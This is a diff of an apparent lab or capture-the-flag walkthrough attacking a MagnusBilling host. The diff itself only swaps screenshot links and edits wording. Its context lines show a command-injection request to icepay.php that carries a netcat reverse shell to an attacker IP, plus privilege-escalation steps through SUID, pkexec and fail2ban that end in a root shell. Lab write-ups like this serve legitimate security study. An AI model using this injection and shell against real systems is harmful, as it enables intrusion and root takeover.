@@ -56,7 +56,7 @@ PORT     STATE SERVICE  REASON         VERSION
 curl -s 'http://10.10.130.88/mbilling/lib/icepay/icepay.php' --get --data-urlencode 'democ=;rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|sh -i 2>&1|nc 10.21.152.228 443 >/tmp/f;'
 ```
 
-![](../../zimage/Pasted%20image%2020250429181019.png)
+![](../../zimage/Pasted%20image%2020250429181109.png)
 
 ![](../../zimage/Pasted%20image%2020250429181043.png)
 
@@ -67,11 +67,12 @@ curl -s 'http://10.10.130.88/mbilling/lib/icepay/icepay.php' --get --data-urlenc
 
 - `sudo -l`
 
-![](../../zimage/Pasted%20image%2020250429181109.png)
+![](../../zimage/Pasted%20image%2020250429181019.png)
 
-- `find / -perm -4000 2>/dev/null` -> Find SUID
+- `find / -perm -4000 2>/dev/null` -> Find setuid
 
 ![](../../zimage/Pasted%20image%2020250429201211.png)
+
 ### pkexec
 - `pkexec --version`
 
@@ -129,5 +130,7 @@ sudo fail2ban-client -c /tmp/fail2ban/ -v restart
 ![](../../zimage/Pasted%20image%2020250430221807.png)
 
 - `/tmp/bash -p` => access root terminal.
-
+ 
 ![](../../zimage/Pasted%20image%2020250430221732.png)
+
+---
